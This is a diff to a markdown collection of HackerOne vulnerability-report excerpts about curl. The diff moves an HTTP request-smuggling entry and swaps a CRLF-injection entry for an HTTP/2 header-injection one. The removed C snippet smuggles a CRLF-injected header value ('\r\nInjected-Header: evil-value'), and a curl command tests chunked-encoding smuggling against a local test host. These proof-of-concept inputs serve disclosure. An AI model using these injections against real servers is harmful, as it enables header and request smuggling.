@@ -1535,17 +1535,6 @@ Source: `hackerone/reports/2025/3249936.md` (https://hackerone.com/reports/32499
    
 ```
 
-## #3793495 Incomplete Suppression of  Transfer-Encoding: chunked Header in HTTP/2 After Redirect From HTTP/1.1 — curl — - — HTTP Request Smuggling
-Source: `hackerone/reports/2026/3793495.md` (https://hackerone.com/reports/3793495)
-
-```
-curl -vvv --http1.1 --no-alpn -L --http2 -k \
-  -H "Transfer-Encoding: chunked" \
-  -H "Content-Type: text/plain" \
-  -d "This is chunked encoding bug test data" \
-  http://test.local:8080/
-```
-
 ## #3235428 CRLF injection in libcurl's SMTP client via --mail-from and --mail-rcpt allows SMTP command smuggling — curl — - — CRLF Injection
 Source: `hackerone/reports/2025/3235428.md` (https://hackerone.com/reports/3235428)
 
@@ -1591,6 +1580,17 @@ $ curl -vf --url "smtp://localhost:1025/" --mail-from "attacker@example.com" --m
 * Connection #0 to host localhost left intact
 ```
 
+## #3793495 Incomplete Suppression of  Transfer-Encoding: chunked Header in HTTP/2 After Redirect From HTTP/1.1 — curl — - — HTTP Request Smuggling
+Source: `hackerone/reports/2026/3793495.md` (https://hackerone.com/reports/3793495)
+
+```
+curl -vvv --http1.1 --no-alpn -L --http2 -k \
+  -H "Transfer-Encoding: chunked" \
+  -H "Content-Type: text/plain" \
+  -d "This is chunked encoding bug test data" \
+  http://test.local:8080/
+```
+
 ## #217058 CRLF injection in info.hacker.one — security — - — CRLF Injection
 Source: `hackerone/reports/2017/217058.md` (https://hackerone.com/reports/217058)
 
@@ -1605,23 +1605,18 @@ Accept: */*
 Response
 ```
 
-## #3741744 CRLF Injection via Custom HTTP Headers — curl — - — CRLF Injection
-Source: `hackerone/reports/2026/3741744.md` (https://hackerone.com/reports/3741744)
+## #3481849 HTTP/2 and HTTP/3 Header Injection in curl — curl — - — HTTP Response Splitting
+Source: `hackerone/reports/2025/3481849.md` (https://hackerone.com/reports/3481849)
 
 ```
-    CURL *curl = curl_easy_init();
-    struct curl_slist *headers = NULL;
-```
-
-```
-    // Simulates attacker-controlled input in a header value
-    headers = curl_slist_append(headers,
-        "X-Custom: legitimate\r\nInjected-Header: evil-value");
+     result = curlx_dyn_addn(&ctx->scratch, STRCONST(": "));
 ```
 
 ```
-    curl_easy_setopt(curl, CURLOPT_URL, "http://httpbin.org/get");
-    curl_easy_setopt(curl, CURLOPT_HTTPHEADER, headers);
-    curl_easy_perform(curl);
+     result = curlx_dyn_addn(&ctx->scratch, (const char *)value, valuelen);  // UNVALIDATED
+```
+
+```
+     result = curlx_dyn_addn(&ctx->scratch, STRCONST("\r\n"));
 ```
 
